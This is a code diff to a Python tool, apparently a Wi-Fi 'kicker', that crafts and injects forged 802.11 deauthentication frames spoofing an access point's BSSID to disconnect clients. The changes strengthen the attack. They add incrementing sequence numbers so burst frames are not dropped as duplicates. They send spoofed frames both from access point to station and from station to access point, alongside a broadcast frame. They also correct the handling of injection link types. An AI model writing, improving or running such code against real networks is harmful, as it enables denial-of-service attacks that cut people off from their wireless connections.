@@ -65,8 +65,9 @@ class InjectionUnavailable(RuntimeError):
 #: Link types that carry raw 802.11. Anything else means the handle frames a
 #: packet as Ethernet and ``pcap_inject`` prepends a fourteen-byte header to
 #: it -- the frame on the air is then malformed, the client ignores it, and the
-#: send reports success.
-RAW_DOT11_DLT = frozenset({105, 127, 163})
+#: send reports success. DLT 163 (AVS) is excluded because we do not prepend an
+#: AVS header.
+RAW_DOT11_DLT = frozenset({105, 127})
 
 #: Minimal 8-byte Radiotap header (version=0, pad=0, length=8 LE, present=0)
 #: required when injecting on DLT_IEEE802_11_RADIOTAP (127) interfaces.
@@ -84,6 +85,9 @@ class Kicker:
     sent: int = 0
     #: Link type the handle was opened with, kept for the failure message.
     datalink: int = 0
+    #: Incrementing 12-bit 802.11 sequence number so burst frames are not
+    #: dropped as duplicate (addr2, seq) frames by receivers.
+    seq: int = 0
 
     def close(self) -> None:
         handle = getattr(self, "handle", None)
@@ -187,28 +191,33 @@ def open_kicker(iface, *, probe: bool = False) -> Kicker:
     return kicker
 
 
-def build_frame(bssid: str, reason: int = REASON_CODE, client: str = "ff:ff:ff:ff:ff:ff") -> bytes:
-    """A deauthentication frame claiming to come from ``bssid``, aimed at ``client``.
+def build_frame(
+    bssid: str,
+    reason: int = REASON_CODE,
+    client: str = "ff:ff:ff:ff:ff:ff",
+    *,
+    seq: int = 0,
+    to_ap: bool = False,
+) -> bytes:
+    """A deauthentication frame for ``bssid`` and ``client``.
 
     Twenty-six bytes, built from the raw octets rather than through scapy's
     layers: 24-byte 802.11 management header plus 2-byte little-endian reason
-    code. Type/subtype 0/12 is management + deauthentication; the sender is the
-    access point, so whoever receives it reads it as the access point forgetting
-    about it -- which is exactly what it means.
-
-    ``client`` defaults to the broadcast address, which every client on the
-    network hears -- the only option when nothing is known about who is on
-    it, and the one that still has the widest reach when something is.
+    code. When ``to_ap`` is False (default), the frame is ``AP -> STA``
+    (``addr1=client, addr2=bssid, addr3=bssid``); when ``to_ap`` is True, it is
+    ``STA -> AP`` (``addr1=bssid, addr2=client, addr3=bssid``). ``seq`` sets
+    the 12-bit 802.11 sequence number in bytes 22–23 (fragment 0).
     """
     bssid_raw = bytes.fromhex(bssid.replace(":", ""))
     client_raw = bytes.fromhex(client.replace(":", ""))
+    addr1, addr2 = (bssid_raw, client_raw) if to_ap else (client_raw, bssid_raw)
     return b"".join((
         bytes((0xC0, 0x00)),   # frame control: management, deauthentication
         b"\x00\x00",           # duration
-        client_raw,            # address 1: receiver -- broadcast, or one MAC
-        bssid_raw,             # address 2: the access point's BSSID
-        bssid_raw,             # address 3: the access point's BSSID
-        b"\x00\x00",           # sequence control
+        addr1,                 # address 1: receiver
+        addr2,                 # address 2: transmitter
+        bssid_raw,             # address 3: BSSID
+        struct.pack("<H", (seq & 0x0FFF) << 4),  # sequence control
         struct.pack("<H", reason),
     ))
 
@@ -232,19 +241,23 @@ def send(kicker: Kicker, bssid: str, count: int = BURST, clients: tuple[str, ...
     target = normalize_bssid(bssid)
     if not target:
         raise ValueError(f"BSSID не похож на MAC: {bssid!r}")
-    targets = ["ff:ff:ff:ff:ff:ff"]
+    targets: list[tuple[str, bool]] = [("ff:ff:ff:ff:ff:ff", False)]
+    seen_clients: set[str] = {"ff:ff:ff:ff:ff:ff", target}
     for client in clients:
         normalized = normalize_bssid(client)
-        if normalized and normalized != target:
-            targets.append(normalized)
+        if normalized and normalized not in seen_clients:
+            seen_clients.add(normalized)
+            targets.append((normalized, False))  # AP -> STA
+            targets.append((normalized, True))   # STA -> AP
     prefix = RADIOTAP_MIN_HEADER if kicker.datalink == 127 else b""
     sent = 0
     for _ in range(max(1, count)):
-        for client in targets:
-            frame = prefix + build_frame(target, client=client)
+        for client, to_ap in targets:
+            frame = prefix + build_frame(target, client=client, seq=kicker.seq, to_ap=to_ap)
             written = kicker.handle.send(frame)  # type: ignore[union-attr]
             if written is not None and written < len(frame):
                 raise OSError(f"адаптер принял {written} из {len(frame)} байт")
+            kicker.seq = (kicker.seq + 1) & 0x0FFF
             sent += 1
     kicker.sent += sent
     return sent
